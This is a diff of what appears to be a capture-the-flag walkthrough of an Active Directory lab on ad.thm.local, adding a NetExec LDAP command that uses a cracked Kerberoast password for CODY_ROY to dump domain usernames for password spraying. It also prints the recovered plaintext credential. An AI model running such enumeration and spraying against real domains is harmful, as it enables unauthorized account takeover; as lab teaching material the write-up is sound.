@@ -101,12 +101,16 @@ john --show kerberoastables.txt
 ```
 
 
-
-
-
 * Crack the retrieved hash using `John the Ripper` or `Hashcat` to recover the credentials for `CODY_ROY`:
   * **Username:** `CODY_ROY`
   * **Password:** `MKO)mko0`
+
+* Extract all domain usernames using `cody_roy`'s credentials and save them to `users.txt` for password spraying:
+
+```bash
+nxc ldap ad.thm.local -u 'cody_roy' -p 'MKO)mko0' --users | grep "LDAP" | awk '{print \$5}' | grep -v "Share" | grep -v "Permissions" | grep -v -- "---" > users.txt
+```
+
 * Perform **Password Spraying** across the enumerated user list to discover that `ZACHARY_HUNT` shares the same password.
 
 ```bash
